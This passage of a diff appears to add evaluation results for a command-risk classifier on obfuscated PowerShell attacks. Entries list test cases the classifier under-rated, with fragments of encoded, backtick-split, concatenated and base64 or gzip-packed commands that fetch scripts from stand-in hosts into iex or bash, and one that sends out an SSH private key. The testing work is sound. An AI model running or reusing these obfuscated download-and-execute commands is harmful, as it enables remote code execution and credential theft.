+            "threat_under_tiered: got T2, expected >= T4",
+            "polyglot_missing_recovery: ['ps-enc1.example', 'iex']"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs `pwsh` script `aQByAG0AIABoAHQAdABwAHMAOgAvAC8AcABzAC0AZQBuAGMAMQAuAGUAeABhAG0AcABsAGUALwBzAHQA...`."
+        },
+        {
+          "id": "cat08_016",
+          "category": "cat08_powershell_linux",
+          "title": "pwsh -enc UTF-16LE piping Invoke-RestMethod to bash",
+          "reasons": [
+            "threat_under_tiered: got T2, expected >= T4",
+            "polyglot_missing_recovery: ['ps-enc2.example', 'bash']"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs `pwsh` script `SQBuAHYAbwBrAGUALQBSAGUAcwB0AE0AZQB0AGgAbwBkACAAaAB0AHQAcABzADoALwAvAHAAcwAtAGUA...`."
+        },
+        {
+          "id": "cat08_017",
+          "category": "cat08_powershell_linux",
+          "title": "pwsh -ec UTF-16LE running WebClient DownloadString into IEX",
+          "reasons": [
+            "threat_under_tiered: got T2, expected >= T4",
+            "polyglot_missing_recovery: ['ps-enc3.example', 'DownloadString']"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs `pwsh` script `SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA...`."
+        },
+        {
+          "id": "cat08_018",
+          "category": "cat08_powershell_linux",
+          "title": "powershell -e UTF-16LE exfiltrating ~/.ssh/id_rsa",
+          "reasons": [
+            "threat_under_tiered: got T2, expected >= T4",
+            "polyglot_missing_recovery: ['ps-enc4.example', 'id_rsa']"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs an inline `powershell` snippet."
+        },
+        {
+          "id": "cat08_019",
+          "category": "cat08_powershell_linux",
+          "title": "Bash wrapper invoking pwsh -EncodedCommand with silent redirection",
+          "reasons": [
+            "threat_under_tiered: got T2, expected >= T4",
+            "polyglot_missing_recovery: ['ps-enc1.example', 'iex']"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs in the background immune to hangup: Runs `pwsh` script `aQByAG0AIABoAHQAdABwAHMAOgAvAC8AcABzAC0AZQBuAGMAMQAuAGUAeABhAG0AcABsAGUALwBzAHQA...`."
+        },
+        {
+          "id": "cat08_020",
+          "category": "cat08_powershell_linux",
+          "title": "pwsh -EncodedCommand with mixed-case flag -EnCoDeDcOmMaNd",
+          "reasons": [
+            "threat_under_tiered: got T2, expected >= T4",
+            "polyglot_missing_recovery: ['ps-enc2.example']"
+          ],
+          "gate_pred": true,
+          "tier": "T2",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs `pwsh` script `SQBuAHYAbwBrAGUALQBSAGUAcwB0AE0AZQB0AGgAbwBkACAAaAB0AHQAcABzADoALwAvAHAAcwAtAGUA...`."
+        },
+        {
+          "id": "cat08_021",
+          "category": "cat08_powershell_linux",
+          "title": "PowerShell backtick obfuscation on Invoke-Expression and Invoke-WebRequest",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4",
+            "polyglot_missing_recovery: ['ps-tick.example', 'Invoke-Expression']"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs `pwsh` script `(I`n`v`o`k`e-`W`e`b`R`e`q`u`e`s`t &#39;https://ps-tick.example/a.ps1&#39;).Conte...`."
+        },
+        {
+          "id": "cat08_022",
+          "category": "cat08_powershell_linux",
+          "title": "PowerShell string concatenation calling iex and irm via call operator &",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4",
+            "polyglot_missing_recovery: ['ps-concat.example', 'iex']"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs `pwsh` script `&amp;(&#39;i&#39;+&#39;ex&#39;) (&amp;(&#39;i&#39;+&#39;rm&#39;) &#39;https://ps...`."
+        },
+        {
+          "id": "cat08_023",
+          "category": "cat08_powershell_linux",
+          "title": "PowerShell format operator -f assembling iex",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4",
+            "polyglot_missing_recovery: ['ps-fmt.example', 'iex']"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs `pwsh` script `&amp;(&#39;{1}{0}&#39; -f &#39;ex&#39;,&#39;i&#39;) (irm &#39;https://ps-fmt.exa...`."
+        },
+        {
+          "id": "cat08_024",
+          "category": "cat08_powershell_linux",
+          "title": "PowerShell char array cast constructing Invoke-Expression",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4",
+            "polyglot_missing_recovery: ['ps-char.example', 'iex']"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs `pwsh` script `$k = ([char[]](105,101,120) -join &#39;&#39;); &amp; $k (irm &#39;https://ps-cha...`."
+        },
+        {
+          "id": "cat08_025",
+          "category": "cat08_powershell_linux",
+          "title": "PowerShell [System.Convert]::FromBase64String decoded into iex",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4",
+            "polyglot_missing_recovery: ['ps-b64utf8.example', 'iex']"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs `pwsh` script `[Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String(&#39;aXJtIGh0...`."
+        },
+        {
+          "id": "cat08_026",
+          "category": "cat08_powershell_linux",
+          "title": "PowerShell IO.Compression.GzipStream + FromBase64String decompressed to iex",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4",
+            "polyglot_missing_recovery: ['ps-gzip.example', 'bash']"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs `pwsh` script `$ms=[IO.MemoryStream]::new([Convert]::FromBase64String(&#39;H4sIAAAAAAAC//PMK8vP...`."
+        },
+        {
+          "id": "cat08_027",
+          "category": "cat08_powershell_linux",
+          "title": "PowerShell -replace operator stripping decoy tokens before iex",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4",
+            "polyglot_missing_recovery: ['ps-rep.example', 'iex']"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs `pwsh` script `(&#39;iZZrm https://ps-rep.example/r.ps1 | iZZex&#39; -replace &#39;ZZ&#39;,...`."
+        },
+        {
+          "id": "cat08_028",
+          "category": "cat08_powershell_linux",
+          "title": "PowerShell variable indirection splitting URL and invoking irm | iex",
+          "reasons": [
+            "threat_under_tiered: got T1, expected >= T4",
+            "polyglot_missing_recovery: ['ps-var.example', 'iex']"
+          ],
+          "gate_pred": true,
+          "tier": "T1",
+          "expected_tier_range": "T4..T4",
+          "tldr": "Runs `pwsh` script `$h=&#39;ps-var.example&#39;; $u=&#39;https://&#39; + $h + &#39;/init.ps1&#39;; i...`."
+        }
+      ],
+      "recorded_at": "2026-12-25 15:24:35 UTC"
     }
   ]
 }
